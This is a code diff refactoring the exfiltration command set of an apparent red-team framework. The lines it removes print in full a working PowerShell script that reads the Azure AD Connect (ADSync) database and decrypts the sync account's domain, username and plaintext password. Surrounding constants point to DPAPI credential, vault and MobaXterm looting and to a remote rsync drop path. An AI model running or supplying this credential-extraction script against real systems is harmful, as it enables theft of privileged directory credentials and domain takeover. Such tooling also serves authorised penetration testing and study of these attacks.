@@ -28,7 +28,17 @@ import cmd2
 import requests
 
 from cli.commands._base import LazyOwnCommandSet
+from cli.commands._base import extract_flag as _extract_flag
 from core.crypto import xor_encrypt_decrypt
+from modules.adconnect import (
+    ADCONNECT_SCRIPT_RELATIVE_PATH,
+    DEFAULT_ADSYNC_CONFIG_LOGIN_DOMAIN,
+    DEFAULT_ADSYNC_CONFIG_LOGIN_USER,
+    DEFAULT_ADSYNC_DATABASE,
+    DEFAULT_ADSYNC_DLL_PATH,
+    DEFAULT_ADSYNC_KEY_ID,
+    render_script,
+)
 from utils import (
     GREEN,
     exfiltration_category,
@@ -82,12 +92,6 @@ EVIDENCE_EXCLUDED_EXTENSIONS = (".grisun0",)
 EVIDENCE_ZIP_FILENAME = "sessions.zip"
 DEFAULT_REG_USERNAME = "henry.vinson"
 DEFAULT_REG_KEY_NAME = "HKU\\\\Software"
-DEFAULT_ADSYNC_DATABASE = "ADSync"
-DEFAULT_ADSYNC_KEY_ID = "1"
-DEFAULT_ADSYNC_DLL_PATH = "C:\\Program Files\\Microsoft Azure AD Sync\\Bin\\mcrypt.dll"
-DEFAULT_ADSYNC_CONFIG_LOGIN_DOMAIN = "forest-login-domain"
-DEFAULT_ADSYNC_CONFIG_LOGIN_USER = "forest-login-user"
-ADCONNECT_SCRIPT_RELATIVE_PATH = "sessions/adconnect.ps1"
 DPLOOT_DEFAULT_BLOB = "DFBE70A7E5CC19A398EBF1B96859CE5D"
 DPLOOT_DEFAULT_ACTION = "blob"
 DPLOOT_ACTION_PROMPT = (
@@ -108,35 +112,6 @@ DPLOOT_NO_ARG_ACTIONS = (
 DPLOOT_MKFILE_ACTIONS = ("certificates", "credentials", "vaults", "rdg")
 DPLOOT_PVK_KEY_ACTIONS = ("mobaxterm", "wam")
 RSYNC_REMOTE_DROP_PATH = "/home/.grisun0"
-ADSYNC_POWERSHELL_TEMPLATE = """Write-Host "AD Connect Sync Credential Extract POC (@_xpn_)`n"
-$client = new-object System.Data.SqlClient.SqlConnection -ArgumentList "Server={server};Database={database};Trusted_Connection=true"
-$client.Open()
-$cmd = $client.CreateCommand()
-$cmd.CommandText = "SELECT private_configuration_xml, encrypted_configuration FROM mms_management_agent WHERE ma_type = 'AD'"
-$reader = $cmd.ExecuteReader()
-$reader.Read() | Out-Null
-$config = $reader.GetString(0)
-$crypted = $reader.GetString(1)
-$reader.Close()
-
-add-type -path '{dll_path}'
-$km = New-Object -TypeName Microsoft.DirectoryServices.MetadirectoryServices.Cryptography.KeyManager
-$km.LoadKeySet([GUID]"{entropy}", [GUID]"{instance_id}", {key_id})
-$key = $null
-$km.GetActiveCredentialKey([ref]$key)
-$key2 = $null
-$km.GetKey(1, [ref]$key2)
-$decrypted = $null
-$key2.DecryptBase64ToString($crypted, [ref]$decrypted)
-
-$domain = (select-xml -Content $config -XPath "//parameter[@name='{config1}']").Node.InnerText
-$username = (select-xml -Content $config -XPath "//parameter[@name='{config2}']").Node.InnerText
-$password = (select-xml -Content $decrypted -XPath "//attribute").Node.InnerText
-
-Write-Host ("Domain: " + $domain)
-Write-Host ("Username: " + $username)
-Write-Host ("Password: " + $password)
-"""
 
 
 def _sessions_path(base_path: str) -> str:
@@ -165,23 +140,6 @@ def _read_first_credential(credentials_file: str) -> tuple[str, str] | None:
         return None
     username, password = first_line.split(":", 1)
     return username, password
-
-
-def _extract_flag(args: list[str], flag: str) -> str | None:
-    """Extract a ``--flag <value>`` pair from a list of arguments.
-
-    Args:
-        args: Token list from ``shlex.split(line)``.
-        flag: The flag name including leading dashes.
-
-    Returns:
-        The flag value or ``None`` if the flag is not present.
-    """
-    try:
-        idx = args.index(flag)
-        return args[idx + 1]
-    except (ValueError, IndexError):
-        return None
 
 
 def _split_file(file_path: str, output_dir: str, chunk_size: int) -> None:
@@ -781,15 +739,15 @@ class ExfiltrationCommandSet(LazyOwnCommandSet):
             input(f"    [!] enter parameter no 2 (default: {DEFAULT_ADSYNC_CONFIG_LOGIN_USER})")
             or DEFAULT_ADSYNC_CONFIG_LOGIN_USER
         )
-        rendered = (
-            ADSYNC_POWERSHELL_TEMPLATE.replace("{server}", server)
-            .replace("{database}", database)
-            .replace("{dll_path}", dll_path)
-            .replace("{entropy}", entropy)
-            .replace("{instance_id}", instance_id)
-            .replace("{key_id}", key_id)
-            .replace("{config1}", config1)
-            .replace("{config2}", config2)
+        rendered = render_script(
+            server=server,
+            database=database,
+            key_id=key_id,
+            instance_id=instance_id,
+            entropy=entropy,
+            dll_path=dll_path,
+            config1=config1,
+            config2=config2,
         )
         with open(ADCONNECT_SCRIPT_RELATIVE_PATH, "w", encoding="utf-8") as handle:
             handle.write(rendered)
